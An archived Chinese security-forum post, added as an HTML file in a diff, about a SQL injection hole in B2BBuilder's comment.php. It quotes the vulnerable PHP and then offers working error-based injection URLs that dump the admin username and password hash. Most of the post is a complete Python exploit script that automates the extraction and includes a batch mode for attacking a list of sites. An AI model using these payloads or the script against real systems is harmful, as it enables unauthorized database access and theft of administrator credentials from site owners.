@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>[我爱t00ls] B2BBuilder 又一注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>[我爱t00ls] B2BBuilder 又一注入漏洞</h1>
+
+<div class="meta">
+
+作者：1006079161
+
+<br>
+
+发布时间：2013-09-05 02:51:59
+
+<br>
+
+浏览：5733
+
+&nbsp;&nbsp;
+
+评论：31
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">[我爱t00ls] B2BBuilder 又一注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-05 02:51:59</span>
+<span class="meta_comments"><a href="articles-24143.html#comments">31</a></span>
+                        <span class="meta_author"><a href="members-profile-6125.html" title="1006079161" rel="author" class="article-meta-data"><i class="fa fa-user"></i>1006079161</a></span>
+                        <span class="meta_eyes">5733</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+嘿嘿 看小小abc发了一个B2BBuilder漏洞，于是乎恍然大悟，不能死啃ecshop了，换个口味 就下载了一套B2BBuilder源码，抽根烟观之，<br>
+<br>
+在comment.php中文件代码如下：<div id="code0"><pre><code class="php">if (!empty($_GET['ctype']))<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($_GET['ctype']==1)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; $sql="select title from ".NEWSD." where&nbsp;&nbsp;nid=".$_GET['conid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($_GET['ctype']==2)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; $sql="select title from ".INFO." where&nbsp;&nbsp;id=".$_GET['conid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($_GET['ctype']==3)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; $sql="select pname as title from ".PRO." where&nbsp; &nbsp;id=".$_GET['conid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($_GET['ctype']==4)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; $sql="select title from ".EXHIBIT." where&nbsp;&nbsp;id=".$_GET['conid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($_GET['ctype']==5)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; $sql="select downname as title from ".down." where&nbsp;&nbsp;id=".$_GET['conid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($_GET['ctype']==7)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; $sql="select projecttitle as title from ".PROJECT." where&nbsp;&nbsp;id=".$_GET['conid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $db-&gt;query($sql);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $titlemsg=$db-&gt;fetchRow();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $titlem=$titlemsg['title'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $tpl-&gt;assign("tmsg",$titlem);<br>
+}&nbsp;&nbsp;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309050251ff62a56d268c661e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309050251ff62a56d268c661e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/130905025139903aed5ee92e08.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/130905025139903aed5ee92e08.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+点好&nbsp;&nbsp;无须解释，直接上exp<br>
+爆账号:<a href="https://www.t00ls.com/comment.php?ctype=2&amp;conid=12345" target="_blank">https://www.t00ls.com/comment.php?ctype=2&amp;conid=12345</a> and(select 1 from(select count(*),concat((select (select (select concat(0x7e,0x27,b2bbuilder_admin.user,0x27,0x7e) from `b2bbuilder`.b2bbuilder_admin Order by user limit 1,1) ) from `information_schema`.tables limit 0,1),floor(rand(0)*2))x from `information_schema`.tables group by x)a) and 1=1 <br>
+<br>
+爆密码：<a href="https://www.t00ls.com/comment.php?ctype=2&amp;conid=12345" target="_blank">https://www.t00ls.com/comment.php?ctype=2&amp;conid=12345</a> and(select 1 from(select count(*),concat((select (select (select concat(0x7e,0x27,unhex(Hex(cast(b2bbuilder_admin.password as char))),0x27,0x7e) from `b2bbuilder`.b2bbuilder_admin Order by user limit 1,1) ) from `information_schema`.tables limit 0,1),floor(rand(0)*2))x from `information_schema`.tables group by x)a) and 1=1<br>
+<br>
+由于我工具的需要，写了个插件 一起共享上来吧，<div id="code1"><pre><code class="py">#! /usr/bin/env python<br>
+#coding=utf-8<br>
+#[我爱t00ls] B2BBuilder 又一注入漏洞&nbsp; &nbsp;by 少校 QQ1006079161<br>
+#参考[url]https://www.t00ls.com/thread-24143-1-1.html[/url]<br>
+<br>
+import re<br>
+import httplib<br>
+<br>
+def get_http_request(arg,site):<br>
+&nbsp; &nbsp; headers = {'User-agent':'Mozilla/5.0 (compatible; Googlebot/2.1; +[url]http://www.google.com/bot.html[/url])'}<br>
+&nbsp; &nbsp; try:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;conn = httplib.HTTPConnection(arg)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;conn.request('GET',site,None,headers)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;httpres = conn.getresponse()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;html = httpres.read()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return html<br>
+&nbsp; &nbsp; except Exception,e:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print e<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return ""<br>
+def get_html(arg,databasename,tablefristname,nb):<br>
+&nbsp; &nbsp; info = []<br>
+&nbsp; &nbsp; username_data = '''/comment.php?ctype=2&amp;conid=12345%20and(select%201%20from(select%20count(*),concat((select%20(select%20(select%20concat(0x7e,0x27,'''+tablefristname+'''_admin.user,0x27,0x7e)%20from%20%60'''+databasename+'''%60.'''+tablefristname+'''_admin%20Order%20by%20user%20limit%20'''+str(nb)+''',1)%20)%20from%20%60information_schema%60.tables%20limit%200,1),floor(rand(0)*2))x%20from%20%60information_schema%60.tables%20group%20by%20x)a)%20and%201=1'''<br>
+&nbsp; &nbsp; password_data = '''/comment.php?ctype=2&amp;conid=12345%20and(select%201%20from(select%20count(*),concat((select%20(select%20(select%20concat(0x7e,0x27,unhex(Hex(cast('''+tablefristname+'''_admin.password%20as%20char))),0x27,0x7e)%20from%20%60'''+databasename+'''%60.'''+tablefristname+'''_admin%20Order%20by%20user%20limit%20'''+str(nb)+''',1)%20)%20from%20%60information_schema%60.tables%20limit%200,1),floor(rand(0)*2))x%20from%20%60information_schema%60.tables%20group%20by%20x)a)%20and%201=1'''<br>
+&nbsp; &nbsp; for testdata in [username_data,password_data]:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;html = get_http_request(arg,testdata)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if html:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;username = re.findall('''Duplicate entry '~'(.{2,30})'~''',html,re.I)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;password = re.findall('''Duplicate entry '~'(\w{32})'~''',html,re.I)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if username:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; info.append(username[0])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if password:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; info.append(password[0])<br>
+&nbsp; &nbsp; return info<br>
+<br>
+def main(arg):<br>
+&nbsp; &nbsp; global nb<br>
+&nbsp; &nbsp; nb = 0<br>
+&nbsp; &nbsp; stop = False<br>
+&nbsp; &nbsp; tableinfo = []<br>
+&nbsp; &nbsp; errors = []<br>
+&nbsp; &nbsp; username_password = []<br>
+&nbsp; &nbsp; data_path = '''/comment.php?ctype=2&amp;conid=1+and%28select+1+from%28select+count%28*%29%2Cconcat%28%28select+%28select+concat%280x7e%2C0x27%2Cunhex%28Hex%28cast%28database%28%29+as+char%29%29%29%2C0x27%2C0x7e%29%29+from+%60information_schema%60.tables+limit+0%2C1%29%2Cfloor%28rand%280%29*2%29%29x+from+%60information_schema%60.tables+group+by+x%29a%29+and+1%3D1'''<br>
+&nbsp; &nbsp; good = get_http_request(arg,data_path)<br>
+&nbsp; &nbsp; if good:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;dataname = re.findall("Duplicate entry '~'(.*?)'~",good,re.I)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tablename = re.findall("title from (.*?)_offer where",good,re.I)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error = re.search("information_schema`.tables|your SQL syntax|check the manual that corresponds|MySQL server version",good,re.I)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if error:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;errors.append("powered by mdbhack QQ1006079161")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if dataname:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;tableinfo.append(dataname[0])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if tablename:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;tableinfo.append(tablename[0])&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; if len(tableinfo) == 2:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while 1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if stop:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;infos = get_html(arg,tableinfo[0],tableinfo[1],nb)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if len(infos) == 2:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; username_password.append(infos)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; nb += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; stop = True<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for username,password in username_password:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print username,password<br>
+&nbsp; &nbsp; else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if errors:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print u"存在sql报错语句,请放入扫描器注入%s/comment.php?ctype=2&amp;conid=shaoxiao" % arg<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print u"不存在注入漏洞!"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+if __name__ == '__main__':<br>
+&nbsp; &nbsp; main("www.t00ls.net")<br>
+&nbsp; &nbsp; '''<br>
+&nbsp; &nbsp; for url in open("url.txt",'r'):#批量开关<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if url.strip().startswith("http"):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;main(url.strip().split('//')[1])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;main(url.strip())<br>
+&nbsp; &nbsp; '''</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/13090717566b890c6a66196862.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/13090717566b890c6a66196862.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/61/25_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6125.html"><span>1006079161</span></a><span class="posts">52篇文章</span><span class="posts">959篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">热爱就是热爱，不弃不离！</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
